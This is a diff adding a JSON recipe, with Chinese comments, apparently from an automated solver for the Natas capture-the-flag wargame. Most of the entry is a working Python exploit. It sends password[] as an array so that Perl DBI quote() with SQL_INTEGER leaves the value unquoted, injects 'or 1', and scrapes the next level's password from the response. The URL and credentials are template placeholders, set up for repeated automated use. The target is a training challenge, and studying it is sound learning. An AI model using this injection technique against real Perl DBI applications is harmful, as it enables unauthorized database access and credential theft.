@@ -1,0 +1,7 @@
+{
+  "id": "natas-quote-list-exec",
+  "title": "Natas30：Perl DBI quote() 列表 + SQL_INTEGER 不加引号，SQL 注入读 natas31",
+  "purpose": "natas30 的 password 经 $dbh->quote()，但传数组 password[]=[payload, 4] 使 quote($v,SQL_INTEGER) 返回不加引号的值，注入 or 1 读 natas31。",
+  "code": "# NATAS_QUOTE_LIST_EXEC: Perl DBI quote() 列表 + SQL_INTEGER 返回不加引号，SQL 注入读 natas31\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"   # natas{level+1}\n\nsession = requests.Session(); session.trust_env = False\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n# password[] 传数组：DBI->quote($value, SQL_INTEGER=4) 返回不加引号的串 => SQL 注入\nresp = session.post(BASE + \"index.pl\",\n                    data={\"username\": TARGET,\n                          \"password\": ['\"sqli\" or 1', 4]}, timeout=15)\n# 响应形如 `... here is your result: natas31<口令>`；口令是紧跟 natas31 的 32 位\nm = re.search(r\"natas\\d+([A-Za-z0-9]{32})\", resp.text)\npws = [m.group(1)] if m else [p for p in re.findall(r\"[A-Za-z0-9]{32}\", resp.text) if p != PASSWORD]\nprint(\"RESULT:\", pws, flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas30 模式、源码含 DBI->quote 时执行一次。"
+}
